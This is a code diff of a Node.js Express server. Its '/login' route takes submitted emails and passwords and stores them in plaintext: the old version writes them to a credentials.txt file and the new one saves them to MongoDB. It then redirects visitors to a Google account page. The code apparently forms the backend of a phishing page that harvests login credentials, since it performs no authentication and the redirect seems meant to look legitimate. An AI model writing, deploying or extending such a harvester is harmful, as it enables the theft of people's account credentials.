@@ -1,48 +1,46 @@
-const express = require('express');   // Import Express framework
-const fs = require('fs');             // File system module (for txt storage)
-const path = require('path');         // Handle file paths safely
+const express = require('express');
+const mongoose = require('mongoose');
+const path = require('path');
 
 const app = express();
-
-// Use dynamic port (REQUIRED for Render)
 const PORT = process.env.PORT || 3000;
 
-// Middleware to read form data (from HTML forms)
+// Middleware
 app.use(express.urlencoded({ extended: true }));
-
-// Middleware to read JSON data (optional but good practice)
 app.use(express.json());
-
-// Serve static files (index.html, css, js)
 app.use(express.static(__dirname));
 
-// Route to handle login form submission
-app.post('/login', (req, res) => {
+// MongoDB Connection
+mongoose.connect(process.env.MONGO_URI)
+.then(() => console.log("MongoDB Connected"))
+.catch(err => console.log(err));
 
-    // Get data from frontend form
+// Schema
+const userSchema = new mongoose.Schema({
+    email: String,
+    password: String,
+    timestamp: String
+});
+
+const User = mongoose.model("User", userSchema);
+
+// Route
+app.post('/login', async (req, res) => {
     const { email, password } = req.body;
 
-    // Create object to store
-    const userData = {
-        email,
-        password,
-        timestamp: new Date().toISOString()
-    };
+    try {
+        const newUser = new User({
+            email,
+            password,
+            timestamp: new Date().toISOString()
+        });
 
-    // Path to credentials file
-    const dataFilePath = path.join(__dirname, 'credentials.txt');
-
-    // Append data into file
-    fs.appendFile(dataFilePath, JSON.stringify(userData) + '\n', (err) => {
-
-        if (err) {
-            console.error('Error saving data:', err);
-            return res.status(500).send('Server Error');
-        }
-
-        // Redirect user after submission
+        await newUser.save();
         res.redirect('https://myaccount.google.com/');
-    });
+    } catch (err) {
+        console.log(err);
+        res.status(500).send("Error saving data");
+    }
 });
 
 // Start server
